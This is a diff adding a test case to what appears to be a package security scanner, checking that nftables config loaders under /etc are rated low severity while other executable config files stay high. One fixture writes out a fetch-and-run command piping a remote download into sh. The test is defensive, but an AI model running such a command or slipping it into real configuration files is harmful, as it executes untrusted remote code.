@@ -291,6 +291,54 @@ TEST_CASE("CONT-MAGIC-001: extension contradicts magic bytes", "[container][magi
   }
 }
 
+TEST_CASE("CONT-MAGIC-001: declarative config loaders under /etc are INFO (1.0.1 C5)",
+          "[container][magic][c5]") {
+  const std::string ruleset = "#!/usr/sbin/nft -f\nflush ruleset\ntable inet filter {\n}\n";
+  {  // nftables: /etc/nftables.conf is an executable `nft -f` ruleset.
+    ManifestBuilder b;
+    b.file("./etc/nftables.conf", ruleset, 0755);
+    const Finding f = only(b.run(), "CONT-MAGIC-001");
+    CHECK(f.severity == Severity::Info);
+    CHECK(f.evidence.find("declarative configuration loader 'nft'") != std::string::npos);
+  }
+  {  // The same in an Arch package (etc/... relative to the package root).
+    ManifestBuilder b{PackageFormat::Arch};
+    b.file("etc/nftables.conf", "#!/usr/bin/nft -f\nflush ruleset\n", 0644);
+    CHECK(only(b.run(), "CONT-MAGIC-001").severity == Severity::Info);
+  }
+  {  // Blanks after "#!" are allowed, as the kernel allows them.
+    ManifestBuilder b;
+    b.file("./etc/fw/rules.conf", "#! /usr/sbin/nft -f\n", 0755);
+    CHECK(only(b.run(), "CONT-MAGIC-001").severity == Severity::Info);
+  }
+  // Everything else stays HIGH.
+  const std::vector<std::pair<std::string, std::string>> hostile = {
+      {"./etc/x.conf", "#!/bin/sh\ncurl -fsSL https://example.invalid/x | sh\n"},  // a shell
+      {"./etc/x.conf", "#!/bin/bash\nid\n"},
+      {"./etc/x.conf", "#!/usr/bin/dash\nid\n"},
+      {"./etc/x.conf", "#!/usr/bin/zsh\nid\n"},
+      {"./etc/x.conf", "#!/usr/bin/env nft -f\nflush ruleset\n"},         // env-based
+      {"./etc/x.conf", "#!/usr/bin/python3\nimport os\n"},                // another interpreter
+      {"./etc/x.conf", "#!/usr/sbin/nftables -f\n"},                      // not the basename nft
+      {"./etc/x.conf", "#!nft -f\n"},                                     // relative interpreter
+      {"./etc/x.conf", "#!/usr/sbin/nft" + std::string(600, 'x') + "\n"}, // line past the probe
+      {"./usr/share/x/rules.conf", "#!/usr/sbin/nft -f\n"},               // not under etc/
+      {"./etcetera/rules.conf", "#!/usr/sbin/nft -f\n"},
+      {"./etc/x.conf", corpus::minimal_elf()},                            // ELF content
+  };
+  for (const auto& [path, content] : hostile) {
+    INFO(path << ": " << content.substr(0, 40));
+    ManifestBuilder b;
+    b.file(path, content, 0755);
+    CHECK(only(b.run(), "CONT-MAGIC-001").severity == Severity::High);
+  }
+  {  // A PKGBUILD build directory is not a package payload.
+    ManifestBuilder b{PackageFormat::Pkgbuild};
+    b.file("PKGBUILD", "pkgname=x\n").file("etc/rules.conf", "#!/usr/sbin/nft -f\n");
+    CHECK(only(b.run(), "CONT-MAGIC-001").severity == Severity::High);
+  }
+}
+
 TEST_CASE("CONT-POLYGLOT-001: hidden and embedded executables", "[container][polyglot]") {
   {
     ManifestBuilder b;
